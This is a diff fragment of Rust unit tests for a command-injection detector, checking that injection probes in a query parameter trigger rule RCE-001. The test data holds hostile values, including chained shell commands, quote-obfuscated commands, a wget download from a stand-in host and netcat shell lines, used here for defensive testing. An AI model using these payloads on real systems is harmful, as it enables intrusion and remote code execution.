+        assert!(!closes("a b;"));
+        assert!(!closes("&a b;"));
+        assert!(!closes(";"));
+    }
+
+    #[test]
+    fn a_command_word_may_change_only_with_inner_quoting_or_a_dollar() {
+        assert!(may_change_under_quote_removal(b"w'h'oami"));
+        assert!(may_change_under_quote_removal(b"$1id"));
+        assert!(may_change_under_quote_removal(b"\"\"id"));
+        assert!(!may_change_under_quote_removal(b"'whoami'"));
+        assert!(!may_change_under_quote_removal(b"id"));
+        assert!(!may_change_under_quote_removal(b"\"\""));
+        assert!(!may_change_under_quote_removal(b"'"));
+    }
+
+    /// The probe rows of the regression audit (RA-02) through the detector,
+    /// as the decoded value of a query parameter.
+    #[test]
+    fn regression_audit_probe_rows_are_detected_in_the_query() {
+        let checker = RceCheck::new();
+        for row in [
+            "a b;id",
+            "a b|id",
+            "a b\nid",
+            "a b;w'h'oami",
+            "a b|w'h'oami",
+            "a b;u'n'ame -a",
+            "a b;w'g'et http://evil.example/x",
+            "a b;p'y'thon -c 'import os'",
+            "a b&&id",
+            "a b||id",
+            "8.8.8.8 -c 1;id",
+            "8.8.8.8 -c1;w'h'oami",
+        ] {
+            let ctx = make_ctx(&format!("host={row}"), "");
+            assert_eq!(
+                checker.check(&ctx).and_then(|d| d.rule_id).as_deref(),
+                Some("RCE-001"),
+                "{row:?}"
+            );
+        }
+    }
+
     /// RCE-020 runs outside the set, yet reports behind every lower rule and
     /// ahead of RCE-021, as it did in the set.
     #[test]
@@ -1804,6 +2484,8 @@ mod tests {
         assert_eq!(rule("nc -l 4444; sh -c id").as_deref(), Some("RCE-020"));
         assert_eq!(rule("run sh -c id").as_deref(), Some("RCE-021"));
         assert_eq!(check.matched_rules("nc -e /etc/passwd"), [3, 19]);
-        assert_eq!(check.matched_rules("nc -l 4444; sh -c id"), [19, 20]);
+        // The chain `4444; sh -c` is also RCE-001 shape 8 (B57); the verdict
+        // above is still RCE-020's, as the set and RCE-020 come first.
+        assert_eq!(check.matched_rules("nc -l 4444; sh -c id"), [0, 19, 20]);
     }
 }
